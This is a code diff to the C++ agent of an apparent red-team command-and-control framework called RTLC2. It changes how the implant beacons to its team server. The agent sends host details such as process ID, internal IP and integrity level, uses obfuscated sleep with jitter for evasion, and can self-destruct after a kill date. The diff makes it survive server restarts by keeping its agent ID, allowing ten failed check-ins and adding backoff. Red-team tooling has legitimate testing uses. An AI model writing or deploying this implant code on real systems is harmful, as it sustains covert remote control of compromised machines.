@@ -1418,9 +1418,17 @@ void Agent::Run() {
 #endif
 
     while (running_) {
-        // Register (or re-register) with team server
-        agent_id_.clear();
-        session_key_.clear();
+        // Only clear identity on first run; on re-registration preserve agent_id
+        // so the server can reconnect us with the same identity
+        if (agent_id_.empty()) {
+            session_key_.clear();
+        } else {
+            // Keep agent_id_ (sent as prior_agent_id), clear session key for new handshake
+            session_key_.clear();
+#ifdef RTLC2_DEBUG
+            fprintf(stderr, "[agent] re-registering with prior_agent_id=%s\n", agent_id_.c_str());
+#endif
+        }
 
         int reg_attempts = 0;
         while (running_ && !Register()) {
@@ -1439,9 +1447,9 @@ void Agent::Run() {
         if (running_) fprintf(stderr, "[agent] registered as %s\n", agent_id_.c_str());
 #endif
 
-        // Main checkin loop
+        // Main checkin loop - tolerate up to 10 failures to survive server restarts
         int consecutive_failures = 0;
-        while (running_ && consecutive_failures < 3) {
+        while (running_ && consecutive_failures < 10) {
             // Check operational time constraints (kill date, working hours)
             if (!IsOperationalTime()) {
                 // If past kill date, self-destruct
@@ -1458,17 +1466,23 @@ void Agent::Run() {
             } else {
                 consecutive_failures++;
 #ifdef RTLC2_DEBUG
-                fprintf(stderr, "[agent] checkin failed (%d/3), will re-register if needed\n",
+                fprintf(stderr, "[agent] checkin failed (%d/10), will re-register if needed\n",
                         consecutive_failures);
 #endif
+                // Progressive backoff after 3 failures (server might be restarting)
+                if (consecutive_failures > 3) {
+                    int extra = (consecutive_failures - 3) * config_.sleep_interval;
+                    if (extra > 120) extra = 120; // cap at 2 min extra
+                    evasion::ObfuscatedSleep(extra, config_.jitter);
+                }
             }
             evasion::ObfuscatedSleep(config_.sleep_interval, config_.jitter);
         }
 
-        // If we got here from failed checkins, re-register
+        // If we got here from failed checkins, re-register (agent_id_ preserved)
         if (running_) {
 #ifdef RTLC2_DEBUG
-            fprintf(stderr, "[agent] lost session, re-registering...\n");
+            fprintf(stderr, "[agent] lost session after 10 failures, re-registering...\n");
 #endif
             evasion::ObfuscatedSleep(config_.sleep_interval, config_.jitter);
         }
@@ -1495,6 +1509,10 @@ bool Agent::Register() {
     json_ss << json::to_string("pid", sysinfo_.pid) << ",";
     json_ss << json::to_string("internal_ip", sysinfo_.internal_ip) << ",";
     json_ss << json::to_string("integrity", sysinfo_.integrity);
+    // Include prior agent ID for reconnection after server restart
+    if (!agent_id_.empty()) {
+        json_ss << "," << json::to_string("prior_agent_id", agent_id_);
+    }
     json_ss << "}";
 
     std::string payload = json_ss.str();
